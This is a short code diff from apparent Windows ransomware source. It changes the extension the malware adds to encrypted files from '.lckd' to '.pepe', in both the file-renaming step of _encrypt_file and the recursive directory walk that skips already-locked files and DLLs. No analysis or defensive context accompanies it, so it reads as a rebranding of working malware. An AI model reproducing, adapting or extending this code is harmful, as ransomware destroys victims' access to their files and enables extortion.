@@ -163,7 +163,7 @@ void _encrypt_file(WCHAR* filePath) {
 
     if (WCHAR* newName = (WCHAR*)_halloc((lstrlenW(filePath) + 7) * sizeof(WCHAR))) {
         lstrcpyW(newName, filePath);
-        lstrcatW(newName, L".lckd");
+        lstrcatW(newName, L".pepe");
 
         if (MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING) != 0) {
         retry:;
@@ -370,7 +370,7 @@ void find_files_recursive(LPCWSTR dirPath)
                                 ||
                                 lstrcmpiW(fd.cFileName + i, L".dll") == 0
                                 ||
-                                lstrcmpiW(fd.cFileName + i, L".lckd") == 0
+                                lstrcmpiW(fd.cFileName + i, L".pepe") == 0
                                 ) {
                                 goto skip;
                             }
